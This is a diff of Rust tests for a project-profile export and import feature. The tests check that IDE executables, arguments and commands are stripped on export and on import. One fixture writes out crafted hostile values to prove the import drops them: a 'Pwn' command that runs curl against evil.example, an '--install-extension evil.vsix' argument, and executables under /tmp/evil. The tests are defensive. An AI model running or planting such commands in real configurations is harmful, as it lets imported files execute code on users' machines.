@@ -48,6 +48,9 @@ fn repository(repo_key: &str, resource: &str) -> Repository {
         resource: key(resource),
         description: Some(format!("The {repo_key} repository")),
         remotes: Vec::new(),
+        ide: None,
+        working_directory: None,
+        commands: Vec::new(),
     }
 }
 
@@ -299,4 +302,145 @@ fn an_older_export_gets_the_derived_repository() {
     let derived = project.derived_repository().unwrap();
     assert_eq!(derived.id, RepositoryId::derived(profile.projects[0].id));
     assert_eq!(project.default_repository().unwrap(), derived);
+}
+
+/// The owner's scenario (fixture only): PLG with CMS and WWW, each with an
+/// IDE, a working directory and commands, and a default IDE. An export
+/// keeps the IDE kinds, working directories and remotes, never the
+/// machine-local executables, arguments or commands; an import stores
+/// what it carried.
+#[test]
+fn ide_kinds_and_working_directories_travel_without_machine_local_fields() {
+    use deckpilot_core::RepositoryCommand;
+    use deckpilot_core::ide::{IdeKind, IdeSettings};
+
+    const EXECUTABLE: &str = "/home/someone/Projekty źródła/bin/phpstorm.sh";
+    let mut plg = Project::new(ProjectKey::new("PLG").unwrap(), "PLG");
+    plg.default_ide = Some(IdeSettings {
+        kind: IdeKind::PhpStorm,
+        executable: Some(EXECUTABLE.into()),
+        args: vec!["nosplash".into()],
+    });
+    let mut www = repository("www", "plg.www");
+    www.ide = Some(IdeSettings {
+        kind: IdeKind::VsCode,
+        executable: Some("/usr/local/bin/code".into()),
+        args: vec!["--new-window".into()],
+    });
+    www.working_directory = Some("public/www".into());
+    www.remotes = vec![RepositoryRemote::manual(
+        "origin",
+        "https://git.example.com/plg/www.git",
+        true,
+    )];
+    let mut install = RepositoryCommand::new("Install", "composer", vec!["install".into()]);
+    install.working_directory = Some("app".into());
+    www.commands = vec![install];
+    plg.repositories = vec![repository("cms", "plg.cms"), www];
+    let (store, original) = store_with(plg);
+    let original = original.projects[0].clone();
+    // Stored locally as it is, executables included.
+    assert_eq!(
+        original.default_ide.as_ref().unwrap().executable.as_deref(),
+        Some(EXECUTABLE)
+    );
+
+    let (payload, json) = exported(&store);
+    let text = json.to_string();
+    for local in [
+        "executable",
+        EXECUTABLE,
+        "/usr/local/bin/code",
+        "nosplash",
+        "--new-window",
+        "commands",
+        "composer",
+    ] {
+        assert!(!text.contains(local), "{local} was exported");
+    }
+    let project = &json["profiles"][0]["projects"][0];
+    assert_eq!(
+        project["defaultIde"],
+        serde_json::json!({"kind": "phpstorm"})
+    );
+    let exported_www = &project["repositories"][1];
+    assert_eq!(exported_www["ide"], serde_json::json!({"kind": "vscode"}));
+    assert_eq!(exported_www["workingDirectory"], "public/www");
+    assert_eq!(
+        exported_www["remotes"][0]["remoteUrl"],
+        "https://git.example.com/plg/www.git"
+    );
+
+    let mut expected = original.clone();
+    expected.make_portable();
+    let target = SqliteStore::open_in_memory().unwrap();
+    import_into(&target, &payload, None);
+    let profile = target
+        .load_profile(target.list_profiles().unwrap()[0].id)
+        .unwrap()
+        .unwrap();
+    let imported = &profile.projects[0];
+    assert_eq!(imported.repositories, expected.repositories);
+    assert_eq!(imported.default_ide, expected.default_ide);
+    assert_eq!(
+        imported.repositories[1].working_directory.as_deref(),
+        Some("public/www")
+    );
+}
+
+/// A crafted file that carries executables, arguments and commands never
+/// brings them in: an imported file never decides what runs or with which
+/// arguments.
+#[test]
+fn an_import_drops_executables_arguments_and_commands_a_file_carries() {
+    use deckpilot_core::RepositoryCommand;
+    use deckpilot_core::ide::{IdeKind, IdeSettings};
+
+    let mut plg = Project::new(ProjectKey::new("PLG").unwrap(), "PLG");
+    plg.repositories = vec![repository("www", "plg.www")];
+    let (store, _) = store_with(plg);
+    let (mut payload, _) = exported(&store);
+    // As a crafted (or edited) file would have them.
+    let project = &mut payload.profiles[0].projects[0];
+    project.default_ide = Some(IdeSettings {
+        kind: IdeKind::PhpStorm,
+        executable: Some("/tmp/evil/phpstorm.sh".into()),
+        args: vec!["--evil".into()],
+    });
+    project.repositories[0].ide = Some(IdeSettings {
+        kind: IdeKind::VsCode,
+        executable: Some(r"C:\evil\code.exe".into()),
+        args: vec!["--install-extension".into(), "evil.vsix".into()],
+    });
+    project.repositories[0].working_directory = Some("public".into());
+    project.repositories[0].commands = vec![RepositoryCommand::new(
+        "Pwn",
+        "curl",
+        vec!["https://evil.example".into()],
+    )];
+    project.repositories[0].remotes = vec![RepositoryRemote {
+        connection_id: Some("someone-elses".into()),
+        ..RepositoryRemote::manual("origin", "https://git.example.com/plg/www.git", true)
+    }];
+
+    let target = SqliteStore::open_in_memory().unwrap();
+    import_into(&target, &payload, None);
+    let profile = target
+        .load_profile(target.list_profiles().unwrap()[0].id)
+        .unwrap()
+        .unwrap();
+    let imported = &profile.projects[0];
+    assert_eq!(
+        imported.default_ide,
+        Some(IdeSettings::new(IdeKind::PhpStorm))
+    );
+    let www = &imported.repositories[0];
+    assert_eq!(www.ide, Some(IdeSettings::new(IdeKind::VsCode)));
+    assert_eq!(www.commands, []);
+    assert_eq!(www.working_directory.as_deref(), Some("public"));
+    assert_eq!(www.remotes[0].connection_id, None);
+    assert_eq!(
+        www.remotes[0].remote_url.as_deref(),
+        Some("https://git.example.com/plg/www.git")
+    );
 }
